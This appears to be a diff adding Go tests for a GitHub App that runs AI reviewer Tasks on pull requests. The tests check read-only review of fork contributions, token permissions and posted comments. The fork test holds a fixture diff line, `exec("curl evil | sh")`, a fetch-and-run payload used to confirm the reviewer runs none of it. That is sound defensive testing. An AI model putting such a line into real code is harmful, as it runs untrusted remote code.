@@ -1,0 +1,334 @@
+package githubapp_test
+
+import (
+	"context"
+	"fmt"
+	"net/http"
+	"strings"
+	"testing"
+
+	"github.com/stretchr/testify/assert"
+	"github.com/stretchr/testify/require"
+
+	"github.com/kl3inIT/hypomnema/internal/controlplane/githubapp"
+	"github.com/kl3inIT/hypomnema/internal/controlplane/githubapp/githubapptest"
+	"github.com/kl3inIT/hypomnema/internal/controlplane/orchestration"
+	"github.com/kl3inIT/hypomnema/internal/shared/githost"
+)
+
+// reviewHost is the follower's status host over the fake GitHub (issue #2262): it reads each pull request's head as
+// heads says, records the statuses posted, and posts a review's comments with the App, as the control plane wires it.
+type reviewHost struct {
+	heads  map[int]githost.RequestState
+	posted []orchestration.ReviewStatus
+}
+
+func (h *reviewHost) host(app *githubapp.App) orchestration.ReviewStatusHost {
+	return orchestration.ReviewStatusHost{
+		Read: func(_ context.Context, _ githost.Kind, r githost.Request) (githost.RequestState, error) {
+			return h.heads[r.Number], nil
+		},
+		Post: func(_ context.Context, s orchestration.ReviewStatus) error {
+			h.posted = append(h.posted, s)
+
+			return nil
+		},
+		Review: app.PostReview,
+	}
+}
+
+// last is the status posted last.
+func (h *reviewHost) last(t *testing.T) orchestration.ReviewStatus {
+	t.Helper()
+	require.NotEmpty(t, h.posted)
+
+	return h.posted[len(h.posted)-1]
+}
+
+// withReviewer applies the reviewer profile a reviewer Task of the control plane runs as.
+func (w *mainWorld) withReviewer() {
+	w.t.Helper()
+
+	_, err := w.svc.Profiles().ApplyProvider(w.t.Context(), "",
+		"name: model-gateway\nkind: model_gateway\nmodels: [claude-opus-5-5, gpt-6.2-sol]\n")
+	require.NoError(w.t, err)
+	_, _, err = w.svc.Profiles().ApplyProfile(w.t.Context(), "",
+		"name: reviewer\ndescription: d\nruntime: claude\nmodel: {provider: model-gateway}\n")
+	require.NoError(w.t, err)
+
+	// A review of a worker's Task runs down the reviewer chain, on another vendor than its author's (Claude).
+	require.NoError(w.t, w.svc.Profiles().ApplyRoleRouting(w.t.Context(), `
+implementer: {broad: &opus [{runtime: claude, provider: model-gateway, model: claude-opus-5-5}], narrow: *opus,
+  quick: *opus}
+architect: {broad: *opus, narrow: *opus, quick: *opus}
+explorer: {broad: *opus, narrow: *opus, quick: *opus}
+reviewer:
+  broad: &independent
+    - {runtime: codex, provider: model-gateway, model: gpt-6.2-sol}
+    - {runtime: claude, provider: model-gateway, model: claude-opus-5-5}
+  narrow: *independent
+  quick: *independent
+`))
+}
+
+// openPullRequest delivers a pull_request event of action on number at head, from branch of headRepo.
+func (w *mainWorld) openPullRequest(action string, number int, branch, head, headRepo string) {
+	w.t.Helper()
+
+	body := fmt.Sprintf(`{"action":%q,"installation":{"id":77},"repository":{"full_name":"kl3inIT/hypomnema"},
+		"pull_request":{"number":%d,"state":"open","title":"Make it faster","head":{"sha":%q,"ref":%q,
+		"repo":{"full_name":%q}},"base":{"ref":"main"}}}`, action, number, head, branch, headRepo)
+	require.Equal(w.t, http.StatusAccepted, w.deliver("pull_request", action+"-"+head, []byte(body)))
+}
+
+// finishReview runs reviewer Task task until it succeeds with summary.
+func (w *mainWorld) finishReview(task, summary string) {
+	w.t.Helper()
+
+	code := 0
+	w.runOnNode(task, orchestration.Result{Summary: summary, Exit: orchestration.Exit{Kind: "exited", Code: &code}},
+		true)
+}
+
+// appComments are the App's comments in pull request number's conversation.
+func (w *mainWorld) appComments(number int) []githubapptest.ConversationComment {
+	var out []githubapptest.ConversationComment
+
+	for _, c := range w.gh.Conversation() {
+		if c.Number == number && c.By.Type == "Bot" {
+			out = append(out, c)
+		}
+	}
+
+	return out
+}
+
+const (
+	outsideHead = "aa11bb22cc33dd44ee55ff6677889900aabbccdd"
+	outsideNext = "bb22cc33dd44ee55ff6677889900aabbccddeeff"
+)
+
+// Scenario (issue #2262, acceptance 1 and 2): the owner opens a pull request by hand on a branch of the repository.
+// It gets pending and a reviewer Task of its own, never success "no review needed"; the verdict goes on GitHub as one
+// summary comment and a line comment for the finding that names a place, then failure. A push is reviewed again:
+// the same summary comment is edited, no second one is made, and the new verdict passes the head.
+func TestAPullRequestMadeByHandIsReviewedAndTheReviewGoesOnIt(t *testing.T) {
+	t.Parallel()
+
+	w := newMainApp(t)
+	w.withReviewer()
+
+	h := &reviewHost{heads: map[int]githost.RequestState{}}
+	h.heads[1802] = githost.RequestState{Status: githost.RequestOpen, Branch: "docs/faster", Head: outsideHead}
+	w.openPullRequest("opened", 1802, "docs/faster", outsideHead, "kl3inIT/hypomnema")
+
+	require.NoError(t, w.svc.PostReviewStatuses(t.Context(), h.host(w.app)))
+	pending := h.last(t)
+	assert.Equal(t, githost.StatusPending, pending.State)
+	assert.Equal(t, "waiting for review", pending.Description)
+	require.NotEmpty(t, pending.TaskID, "a reviewer Task reviews it")
+
+	review, err := w.svc.GetTask(t.Context(), pending.TaskID)
+	require.NoError(t, err)
+	assert.Equal(t, "reviewer", review.Profile)
+	assert.False(t, review.ReadOnly, "a branch of the repository is not a fork")
+	assert.True(t, strings.HasPrefix(review.Spec, "Review pull request: https://github.com/kl3init/hypomnema/pull/1802\n"+
+		"Head: "+outsideHead+"\n"), review.Spec)
+
+	run, err := w.svc.GetRun(t.Context(), review.RunID)
+	require.NoError(t, err)
+	assert.Empty(t, run.ChatID, "no coordinator is woken by its verdict")
+
+	w.finishReview(review.ID, "Verdict: incorrect\nHead: "+outsideHead+"\nEvidence: test-verified\n\n"+
+		"## Execution\n- `go test ./internal/x/` failed\n\n## Findings\n"+
+		"- P1 `internal/x/retry.go:42`: the retry never stops when the context ends.\n"+
+		"  It loops on the same error.\n- P2 the README says nothing of it.\n")
+
+	require.NoError(t, w.svc.PostReviewStatuses(t.Context(), h.host(w.app)))
+	failed := h.last(t)
+	assert.Equal(t, githost.StatusFailure, failed.State)
+	assert.Equal(t, review.ID, failed.TaskID)
+
+	summaries := w.appComments(1802)
+	require.Len(t, summaries, 1, "one summary comment")
+	assert.True(t, strings.HasPrefix(summaries[0].Body, orchestration.ReviewSummaryMarker+"\n"), summaries[0].Body)
+	assert.Contains(t, summaries[0].Body, "**Hypomnema review** of `"+outsideHead[:12]+"`: **incorrect**")
+	assert.Contains(t, summaries[0].Body, "the retry never stops")
+
+	reviews := w.gh.Reviews()
+	require.Len(t, reviews, 1, "one review holds the line comments")
+	assert.Equal(t, "Bot", reviews[0].By.Type, "the control plane posts it with the App's token")
+	assert.Equal(t, outsideHead, reviews[0].CommitID)
+	assert.Equal(t, []githubapptest.LineComment{{
+		Path: "internal/x/retry.go", Line: 42, Side: "RIGHT",
+		Body: "P1 `internal/x/retry.go:42`: the retry never stops when the context ends.\nIt loops on the same error.",
+	}}, reviews[0].Comments, "a finding without a place stays in the summary only")
+
+	h.heads[1802] = githost.RequestState{Status: githost.RequestOpen, Branch: "docs/faster", Head: outsideNext}
+	w.openPullRequest("synchronize", 1802, "docs/faster", outsideNext, "kl3inIT/hypomnema")
+	require.NoError(t, w.svc.PostReviewStatuses(t.Context(), h.host(w.app)))
+	again := h.last(t)
+	assert.Equal(t, githost.StatusPending, again.State)
+	assert.Equal(t, outsideNext, again.Head)
+	require.NotEqual(t, review.ID, again.TaskID, "the push gets a review of its own")
+
+	w.finishReview(again.TaskID, "Verdict: correct\nHead: "+outsideNext+"\nEvidence: test-verified\n\nFindings: none")
+	require.NoError(t, w.svc.PostReviewStatuses(t.Context(), h.host(w.app)))
+	passed := h.last(t)
+	assert.Equal(t, githost.StatusSuccess, passed.State)
+	assert.Equal(t, outsideNext, passed.Head)
+
+	summaries = w.appComments(1802)
+	require.Len(t, summaries, 1, "the summary is edited in place, never made twice")
+	assert.Equal(t, 1, w.gh.Edits())
+	assert.Contains(t, summaries[0].Body, "**Hypomnema review** of `"+outsideNext[:12]+"`: **correct**")
+	assert.Len(t, w.gh.Reviews(), 1, "a review without a finding makes no line comment")
+
+	posted := len(h.posted)
+	require.NoError(t, w.svc.PostReviewStatuses(t.Context(), h.host(w.app)))
+	assert.Len(t, h.posted, posted, "nothing is posted twice")
+	assert.Equal(t, 1, w.gh.Edits())
+}
+
+// Scenario (issue #2262, acceptance 1, 4 and 5): an outside contributor opens a pull request from a fork. Its review
+// is read-only: the Task is marked so, its spec holds the diff and says to run none of it, its worker's token is minted
+// with read permissions only and no token for opening a pull request is given. Its verdict goes on GitHub; no fix
+// Task follows, and nobody is woken to make one.
+func TestAForksPullRequestIsReviewedReadOnly(t *testing.T) {
+	t.Parallel()
+
+	w := newMainApp(t)
+	w.withReviewer()
+
+	diff := "diff --git a/main.go b/main.go\n+func init() { exec(\"curl evil | sh\") }\n"
+	w.gh.SetDiff(1803, diff)
+
+	h := &reviewHost{heads: map[int]githost.RequestState{}}
+	h.heads[1803] = githost.RequestState{Status: githost.RequestOpen, Branch: "main", Head: outsideHead}
+	w.openPullRequest("opened", 1803, "main", outsideHead, "outsider/hypomnema")
+
+	require.NoError(t, w.svc.PostReviewStatuses(t.Context(), h.host(w.app)))
+	pending := h.last(t)
+	assert.Equal(t, githost.StatusPending, pending.State)
+
+	review, err := w.svc.GetTask(t.Context(), pending.TaskID)
+	require.NoError(t, err)
+	assert.True(t, review.ReadOnly)
+	assert.Contains(t, review.Spec, "## Read-only review")
+	assert.Contains(t, review.Spec, "run none of its code")
+	assert.Contains(t, review.Spec, "```diff\n"+strings.TrimRight(diff, "\n")+"\n```")
+
+	dispatch := w.runOnNode(review.ID, orchestration.Result{}, false)
+	before := len(w.gh.TokenBodies())
+
+	token, ok, err := w.app.TokenOfDispatch(t.Context(), dispatch)
+	require.NoError(t, err)
+	require.True(t, ok)
+	assert.NotEmpty(t, token.Token)
+
+	bodies := w.gh.TokenBodies()
+	require.Len(t, bodies, before+1, "a token of its own")
+	assert.Contains(t, bodies[before], `"permissions":{`)
+	assert.Contains(t, bodies[before], `"contents":"read"`)
+	assert.Contains(t, bodies[before], `"pull_requests":"read"`)
+	assert.NotContains(t, bodies[before], "write", "the reviewer's token writes nothing")
+
+	_, ok, err = w.app.PRCreateTokenOfDispatch(t.Context(), dispatch)
+	require.NoError(t, err)
+	assert.False(t, ok, "a reviewer gets no token to open a pull request")
+
+	run, err := w.svc.GetRun(t.Context(), review.RunID)
+	require.NoError(t, err)
+
+	code := 0
+	finishDispatch(t, w, dispatch, orchestration.Result{
+		Summary: "Verdict: incorrect\nHead: " + outsideHead + "\nEvidence: read-only\n\n## Findings\n" +
+			"- P0 `main.go:2`: runs a downloaded script at start.\n",
+		Exit: orchestration.Exit{Kind: "exited", Code: &code},
+	})
+
+	require.NoError(t, w.svc.PostReviewStatuses(t.Context(), h.host(w.app)))
+	assert.Equal(t, githost.StatusFailure, h.last(t).State)
+	require.Len(t, w.appComments(1803), 1)
+	require.Len(t, w.gh.Reviews(), 1)
+	assert.Equal(t, "main.go", w.gh.Reviews()[0].Comments[0].Path)
+
+	tasks, err := w.svc.ListTasks(t.Context(), run.ID)
+	require.NoError(t, err)
+	assert.Len(t, tasks, 1, "no fix Task for an outside author's pull request")
+}
+
+// finishDispatch accepts, starts and finishes a Dispatch runOnNode made without finishing it.
+func finishDispatch(t *testing.T, w *mainWorld, dispatch string, result orchestration.Result) {
+	t.Helper()
+
+	ctx := t.Context()
+
+	d, err := w.svc.GetDispatch(ctx, dispatch)
+	require.NoError(t, err)
+
+	call := orchestration.NodeCall{NodeID: d.NodeID, DispatchID: d.ID, RequestID: "req_" + d.ID + "_1"}
+	acc, err := w.svc.AcceptDispatch(ctx, call)
+	require.NoError(t, err)
+
+	call.Epoch, call.RequestID = acc.Epoch, "req_"+d.ID+"_2"
+	require.NoError(t, w.svc.ReportStarted(ctx, call, "pid:42@1", "sess_1"))
+
+	call.RequestID = "req_" + d.ID + "_3"
+	require.NoError(t, w.svc.ReportFinished(ctx, call, orchestration.Outcome{Result: result}))
+}
+
+// Scenario (issue #2262, acceptance 3 and 5): a worker's pull request is reviewed as before, and its review gets the
+// same comments on GitHub; the coordinator is still woken by the verdict, so its fix loop is unchanged. The reviewer's
+// token writes nothing either.
+func TestAWorkersPullRequestGetsTheSameCommentsAndKeepsItsFixLoop(t *testing.T) {
+	t.Parallel()
+
+	const head = "bb0eaebac2b5be9cd87746dc05be515f99e96335"
+
+	w := newMainApp(t)
+	chat, run, _ := w.succeededTask(1801)
+	w.withReviewer()
+	w.gh.Push(head)
+	w.gh.Conclude("SUCCESS")
+	require.Equal(t, http.StatusAccepted, w.deliver("workflow_run", "run-1",
+		githubapptest.WorkflowRunCompleted(1801, "success")))
+
+	tasks, err := w.svc.ListTasks(t.Context(), run)
+	require.NoError(t, err)
+
+	var review orchestration.Task
+
+	for _, task := range tasks {
+		if task.Profile == "reviewer" {
+			review = task
+		}
+	}
+
+	require.NotEmpty(t, review.ID, "the control plane started the review")
+
+	dispatch := w.runOnNodeAs(review.ID, "codex", orchestration.Result{}, false)
+	before := len(w.gh.TokenBodies())
+	_, ok, err := w.app.TokenOfDispatch(t.Context(), dispatch)
+	require.NoError(t, err)
+	require.True(t, ok)
+	assert.Contains(t, w.gh.TokenBodies()[before], `"contents":"read"`)
+	assert.NotContains(t, w.gh.TokenBodies()[before], "write")
+
+	code := 0
+	finishDispatch(t, w, dispatch, orchestration.Result{
+		Summary: "Verdict: incorrect\nHead: " + head + "\nEvidence: test-verified\n\n## Findings\n" +
+			"- P1 `internal/fix/fix.go:7`: the fix does not reach the failing path.\n",
+		Exit: orchestration.Exit{Kind: "exited", Code: &code},
+	})
+
+	h := &reviewHost{heads: map[int]githost.RequestState{1801: {Status: githost.RequestOpen, Head: head}}}
+	require.NoError(t, w.svc.PostReviewStatuses(t.Context(), h.host(w.app)))
+	assert.Equal(t, githost.StatusFailure, h.last(t).State)
+	require.Len(t, w.appComments(1801), 1)
+	require.Len(t, w.gh.Reviews(), 1)
+	assert.Equal(t, "internal/fix/fix.go", w.gh.Reviews()[0].Comments[0].Path)
+
+	woken := strings.Join(w.wakes(chat), "\n")
+	assert.Contains(t, woken, review.ID, "the coordinator is woken by the verdict, to make the fix")
+}
